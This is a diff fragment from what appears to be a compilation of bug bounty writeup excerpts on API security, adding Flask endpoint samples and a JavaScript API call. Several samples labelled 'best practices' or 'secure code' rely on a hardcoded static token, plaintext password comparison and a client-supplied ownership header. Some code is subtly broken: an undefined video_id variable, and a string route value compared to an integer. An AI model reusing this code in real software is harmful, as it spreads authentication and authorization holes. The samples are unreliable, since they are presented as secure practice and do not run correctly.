+    if user_role != "admin" and request.method != "POST":
+        return False
+    return True
+# Endpoint to retrieve all feedbacks (secure code)
+@app.route("/api/feedbacks", methods=["GET"])
+def get_feedbacks():
+    if not authenticate_and_authorize():
+        return jsonify({"message": "Unauthorized access."}), 403
+    return jsonify(feedback_data)
+```
+
+## 266. How I found two api vulnerabilities by analyzing JS source code
+- Source: `telegram writeups (verbatim excerpts)`
+
+```
+export function updateCTA(videoId: string, ctaURL: string, ctaText: string) {
+    return getResults(
+        appendQuery(`${TARGET_API_URL}videos/${video_id}/cta`, {
+            api_key: WEB_API_KEY,
+            link: ctaURL,
+            text: ctaText,
+        }),
+        {
+            method: ctaText ? 'put' : 'delete',
+        }
+    )
+}
+```
+
+## 267. Bug Bounty Hunting — API Security Best Practices
+- Source: `telegram writeups (verbatim excerpts)`
+
+```
+from flask import Flask, request, jsonify
+app = Flask(__name__)
+users = {
+    "user1": {
+        "username": "user1",
+        "name": "John Doe",
+        "email": "john@example.com"
+    },
+    "user2": {
+        "username": "user2",
+        "name": "Jane Smith",
+        "email": "jane@example.com"
+    }
+}
+@app.route("/profile/<username>", methods=["PUT"])
+def update_profile(username):
+    
+    if request.headers.get("Authorization") != "valid_token":
+        return jsonify({"error": "Unauthorized access!"}), 401
+    
+    if username in users:
+        user = users[username]
+        user["name"] = request.json.get("name", user["name"])
+        user["email"] = request.json.get("email", user["email"])
+        return jsonify({"message": "Profile updated!"}), 200
+    else:
+        return jsonify({"error": "User not found!"}), 404
+if __name__ == "__main__":
+    app.run()
+```
+
+## 268. Bug Bounty Hunting — API Security Best Practices
+- Source: `telegram writeups (verbatim excerpts)`
+
+```
+from flask import Flask, request, jsonify
+app = Flask(__name__)
+users = {
+    "user1": {
+        "username": "user1",
+        "password": "password1",
+        "name": "John Doe"
+    },
+    "user2": {
+        "username": "user2",
+        "password": "password2",
+        "name": "Jane Smith"
+    }
+}
+@app.route("/login", methods=["POST"])
+def login():
+    username = request.json.get("username")
+    password = request.json.get("password")
+    if username in users and users[username]["password"] == password:
+        return jsonify({"message": "Login successful!"}), 200
+    else:
+        return jsonify({"error": "Invalid credentials!"}), 401
+@app.route("/order", methods=["POST"])
+def place_order():
+    
+    if request.headers.get("Authorization") != "valid_token":
+        return jsonify({"error": "Unauthorized access!"}), 401
+    
+    return jsonify({"message": "Order received successfully!"}), 200
+if __name__ == "__main__":
+    app.run()
+```
+
+## 269. Bug Bounty Hunting — API Security Best Practices
+- Source: `telegram writeups (verbatim excerpts)`
+
+```
+from flask import Flask, request, jsonify
+app = Flask(__name__)
+projects = {
+    "project1": {
+        "id": "project1",
+        "name": "Project 1",
+        "description": "This is project 1",
+        "owner": "user1"
+    },
+    "project2": {
+        "id": "project2",
+        "name": "Project 2",
+        "description": "This is project 2",
+        "owner": "user2"
+    }
+}
+@app.route("/project/<project_id>", methods=["PUT"])
+def update_project(project_id):
+    if request.headers.get("Authorization") != "valid_token":
+        return jsonify({"error": "Unauthorized access!"}), 401
+    # Yetkilendirme kontrolü
+    if project_id in projects and projects[project_id]["owner"] != request.headers.get("User"):
+        return jsonify({"error": "Unauthorized access!"}), 403
+    # Proje güncelleme işlemi
+    project = projects[project_id]
+    project["name"] = request.json.get("name", project["name"])
+    project["description"] = request.json.get("description", project["description"])
+    return jsonify({"message": "Project updated!"}), 200
+if __name__ == "__main__":
+    app.run()
+```
+
+## 270. Bug Bounty Hunting — API Security Best Practices
+- Source: `telegram writeups (verbatim excerpts)`
+
+```
+from flask import Flask, request, jsonify
+app = Flask(__name__)
+files = []
+@app.route("/upload", methods=["POST"])
+def upload_file():
+    file = request.files.get("file")
+    if file.content_length > 10 * 1024 * 1024:
+        return jsonify({"error": "File size exceeds limitation!"}), 413
+    files.append(file)
+    return jsonify({"message": "File uploaded successfully!"}), 200
+@app.route("/download/<file_id>", methods=["GET"])
+def download_file(file_id):
+    if file_id >= len(files):
+        return jsonify({"error": "File not found!"}), 404
+    file = files[file_id]
+    return jsonify({"message": "The file has been downloaded!"}), 200
+if __name__ == "__main__":
+    app.run()
+```
+
+## 271. Bug Bounty Hunting — API Security Best Practices
+- Source: `telegram writeups (verbatim excerpts)`
+
+```
+import requests
+api_key = "API_KEY"
+def get_news_data():
+    api_url = "https://api.news.com/news"
+    
+    headers = {
+        "Authorization": api_key
+    }
+    
+    response = requests.get(api_url, headers=headers)
+    data = response.json()
+    
+    print(data)
+get_news_data()
+```
